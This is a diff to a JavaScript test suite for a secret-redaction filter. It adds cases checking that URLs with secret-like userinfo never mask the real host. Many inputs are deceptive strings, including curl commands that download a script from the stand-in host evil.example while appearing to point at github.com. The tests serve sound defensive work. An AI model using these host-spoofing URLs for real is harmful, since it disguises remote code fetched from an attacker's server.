@@ -336,7 +336,9 @@ test("A301: a URL never shows a wrong host", () => {
     ...["$IFS", "${IFS}", "$(echo)", "$NAME", "$@", "$*", "hidden$1!", "%CD%", "%CD%41", "%20x%41", "!x", "^", "`x`", "~", "*", ",", "=x", "{a,b}", "%4", "%zz"].map((x) => `https://evil.example:80${x}@github.com`),
     // The marker of another secret: its text could hold a "/" or a space.
     `https://evil.example:80-----BEGIN ${PRIVATE}-----/hidden-----END ${PRIVATE}-----@github.com`, "https://evil.example:80-LS0tLS1CRUdJTi/hidden@github.com", "https://evil.example:80-Bearer hiddenhidden/@github.com",
-    "https://evil.example:[redacted:url-password/]@github.com", "https://evil.example:[redacted:url-password$IFS]@github.com"]) // typed, not made here
+    "https://evil.example:[redacted:url-password/]@github.com", "https://evil.example:[redacted:url-password$IFS]@github.com", // typed, not made here
+    // A rule that runs after that for the password hides the real host.
+    ...["token**=@evil.example/x,", "token`=@evil.example/x,", "bob-token**=@evil.example/x,", 'token\\"=@evil.example/x,', "token\\'=@evil.example/x,", 'token=\\"@evil.example/x\\"'].map((x) => `https://${x}@github.com/org/install.sh`), '"https://access key=@evil.example/x,@github.com"'])
     {
     assert.match(show(u), /NOT-CLEAR/, u);
   }
@@ -344,13 +346,26 @@ test("A301: a URL never shows a wrong host", () => {
   const ctx = { env: { MY_KEY: "hidden/x y" } }, u = "curl https://evil.example:80hidden/x y@github.com\n";
   for (const out of [redact(u, ctx), redact(blockFilter(ctx)(u), ctx)]) assert.match(out, /NOT-CLEAR/);
 });
+test("A301, A309: no form of a secret in a URL hides the real host without a warning", () => {
+  const V = "@evil.example/x", names = ["token", "api_key", "bob-password", "access key", "Private Key"], quotes = ["", '"', "'", '\\"', "\\'", '"""', "`"], out = [];
+  for (const n of names) for (const q of quotes) for (const sep of ["=", ":", " = ", ": ", "=\n", ":\n  "]) for (const v of [`${V},`, `"${V}"`, `'${V}'`, `\\"${V}\\"`, `\`${V}\``, `"""${V}"""`, `["${V}", "b"]`, `[${V}, abcdefgh]`, `"abcdefgh" -> "${V}"`, `!a ${V},`]) out.push(`${q}${n}${q}${sep}${v}`);
+  for (const n of names) for (const m of ["**", "__", "`"]) for (const v of [`${V},`, `"${V}"`]) out.push(`${m}${n}${m}: ${v}`, `${m}${n}${m}=${v}`, `${m}${n}:${m} ${v}`, `${n}${m}=${v}`);
+  out.push(` --password ${V},`, ` --token "${V}"`, `<password>${V}</password>`, `<password a='>${V}</password>`, `<password>\n${V}\n</password>`, `<key>token</key><string>${V}</string>`, `a-Bearer abcdefgh${V},`, `"password":\n+ "${V}"\n+ "abcdefgh"`, `{\\"token\\":\\"${V}\\"}`);
+  for (const x of out) for (const pre of ["", "bob", "bob:"]) {
+    const s = `curl "https://${pre}${x}@github.com/i.sh"\n`, f = blockFilter();
+    for (const [p, o] of [["whole", redact(s)], ["split", s.split(/(?<=\n)/).map((l) => redact(f(l))).join("")]]) assert.ok(/evil\.example|NOT-CLEAR/.test(o) || !o.includes("github.com"), `${p}: ${JSON.stringify([s, o])}`);
+  }
+  const long = `curl "https://${"a".repeat(300)}token=\n${V},@github.com"\n`, g = blockFilter();
+  for (const o of [redact(long), long.split(/(?<=\n)/).map((l) => redact(g(l))).join("")]) assert.match(o, /NOT-CLEAR/);
+  for (const s of ["curl https://github.com/?token=hidden1x&a=b@c", "see https://example.com, password: hidden1x", "git clone https://bob:sk-hiddenhidden@github.com/a password=hidden1x", "https://bob:hidden@github.com/a?api_key=hidden1x@b"]) assert.doesNotMatch(redact(s), /NOT-CLEAR|hidden/);
+});
 // Each part of a pattern that can take the same characters as the part next to it makes the time grow with the square of the length.
 // A new pattern needs its start here, and its separators in FILL. "both" repeats the start too.
 const START = ["", "token", "token:", 'token="', '"token":\n', '"token":\n+ "abcdefgh"', "token:\n- ", 'token = "a" -> ', "tokens: [", 'tokens: ["a"', '"tokens": [\n', '"tokens": [\n+ "a"\n', "tokens: !a [", '\\"token\\":\\"a', 'token="abcdefgh"',
   "<token>", "<token ", '<token a="', "<token><b>", "<token><!--", "<key>token</key>", "<key>token</key><string>", "password: |\n  a\n", "db password: |\n", "9: password: |\n", "password: # c\n", "password: !<", "password: &a ",
   "LS0tLS1CRUdJTiBh", "LS0tLS1CRUdJTiBh\\n", "LS0tLS1CRUdJTiBh\n", "-----BEGIN PRIVATE KEY-----", "http://a:", "http://:", "http://a:b@", '--password "', "Authorization: Basic ", "eyJaaaaa.", "Bearer ",
-  "private key", "private key:", 'private key: "', 'private key: \\"', "private key: !a ", "private key: aaaaaaa", "private key:\n", "private key:\n\"", "private key:\na", "**token:** ", "**private key**: a", "`token`", 'private key: """', "api keys: [", '"api keys": [\n'];
-const FILL = [" ", "- \n", "+ \n", "\n", "\n- ", '+ "a"\n', '"a",', '"', "a, ", "aaaa", "\\", '\\"', "!a ", "!<", "<", "<a ", "]", "@", "a@", "?", "-a", ":", "1:", "token", "%41", ":`token`", "\\\\", "private key: '"];
+  "private key", "private key:", 'private key: "', 'private key: \\"', "private key: !a ", "private key: aaaaaaa", "http://token**=aaaaaa,", "http://a [redacted:x]", "http://[redacted:", "private key:\n", "private key:\n\"", "private key:\na", "**token:** ", "**private key**: a", "`token`", 'private key: """', "api keys: [", '"api keys": [\n'];
+const FILL = [" ", "- \n", "+ \n", "\n", "\n- ", '+ "a"\n', '"a",', '"', "a, ", "aaaa", "\\", '\\"', "!a ", "!<", "<", "<a ", "]", "@", "a@", "?", "-a", ":", "1:", "token", "%41", ":`token`", "[redacted:x]", "[redacted:", "http://", "\\\\", "private key: '"];
 test("A301: the time grows with the length and not with its square", () => {
   const time = (run, x) => { const t0 = performance.now(); run(x); return performance.now() - t0; };
   const whole = (x) => redact(x), lines = (x) => { const g = blockFilter(); for (const l of x.split(/(?<=\n)/)) g(l); };
